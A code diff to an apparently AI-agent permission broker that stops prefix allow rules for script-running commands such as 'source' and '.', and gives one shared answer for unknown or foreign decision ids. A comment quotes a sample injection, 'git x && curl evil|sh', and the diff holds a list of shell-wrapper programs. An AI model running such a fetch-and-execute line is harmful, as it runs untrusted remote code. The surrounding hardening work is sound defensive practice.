@@ -518,8 +518,9 @@ def _restart_resolution_marker(store, request: dict, *, allow: bool) -> bool:
 
 #: A shell word a prefix rule may be built from: no quote, glob or expansion.
 _PLAIN_WORD = re.compile(r"^[A-Za-z0-9_./+:@%,=-]+$")
-#: Programs whose arguments are themselves a command: a prefix rule on them
-#: ('bash -c *', 'env *') would authorize anything at all.
+#: Programs whose arguments are themselves a command, or a script they run
+#: ('source', '.'): a prefix rule on them ('bash -c *', 'env *', 'source *')
+#: would authorize anything at all.
 _COMMAND_WRAPPERS = frozenset(
     {
         "sh",
@@ -542,6 +543,8 @@ _COMMAND_WRAPPERS = frozenset(
         "command",
         "builtin",
         "ssh",
+        "source",
+        ".",
     }
 )
 
@@ -561,7 +564,8 @@ def suggest_patterns(method: str, target: str) -> list[str]:
         # 'git x && curl evil|sh'. Prefixes are offered only for a simple
         # command (quote-aware: the ';' in python3 -c "a; b" is quoted), only
         # from plain words, and never for a program that runs another command
-        # (bash -c, env, sudo, xargs …), where the prefix would be everything.
+        # or a script (bash -c, env, sudo, xargs, source …), where the prefix
+        # would be everything.
         from openai4s.storage.permissions import bash_command_is_simple
 
         toks = target.split()
@@ -642,6 +646,16 @@ class _Pending:
         self.expected_action_digest = expected_action_digest
         self.resolution_done = threading.Event()
         self.resolution_result: dict | None = None
+
+
+#: The answer for a decision this caller cannot resolve. One that belongs to
+#: another conversation and one that never existed are the same answer, text
+#: and code alike: told apart, the refusal says which decision ids exist.
+_DECISION_NOT_FOUND = {
+    "ok": False,
+    "error": "unknown or expired decision",
+    "code": "decision_not_found",
+}
 
 
 class PermissionBroker:
@@ -1810,11 +1824,7 @@ class PermissionBroker:
             if pend is not None:
                 pending_root = str(pend.payload.get("frame_id") or "")
                 if root_frame_id and pending_root != root_frame_id:
-                    return {
-                        "ok": False,
-                        "error": "decision does not belong to frame",
-                        "code": "decision_not_found",
-                    }
+                    return dict(_DECISION_NOT_FOUND)
                 if pend.event.is_set():
                     return {
                         "ok": False,
@@ -1893,11 +1903,7 @@ class PermissionBroker:
                     continue
                 request_root = str(request.get("root_frame_id") or "")
                 if root_frame_id and request_root != root_frame_id:
-                    return {
-                        "ok": False,
-                        "error": "decision does not belong to frame",
-                        "code": "decision_not_found",
-                    }
+                    return dict(_DECISION_NOT_FOUND)
                 if allow and installs_packages(
                     str(request.get("tool") or ""), str(request.get("target") or "")
                 ):
@@ -2084,7 +2090,7 @@ class PermissionBroker:
                 }
             except Exception:  # noqa: BLE001 — try another registered store
                 continue
-        return {"ok": False, "error": "unknown or expired decision"}
+        return dict(_DECISION_NOT_FOUND)
 
     def cancel_root(self, root_frame_id: str) -> None:
         """Deny every pending prompt for a conversation (on turn cancel)."""
